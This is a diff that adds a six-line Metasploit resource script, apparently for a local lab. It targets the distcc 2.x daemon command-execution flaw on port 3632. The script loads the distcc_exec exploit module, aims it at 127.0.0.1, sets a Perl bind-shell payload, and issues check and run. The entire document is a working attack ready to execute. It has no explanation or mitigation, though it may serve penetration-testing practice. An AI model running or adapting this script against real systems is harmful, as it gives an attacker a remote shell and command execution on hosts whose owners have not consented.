@@ -1,0 +1,6 @@
+# distcc 2.x daemon command execution (port 3632)
+use exploit/unix/misc/distcc_exec
+set RHOSTS 127.0.0.1
+set PAYLOAD cmd/unix/bind_perl
+check
+run
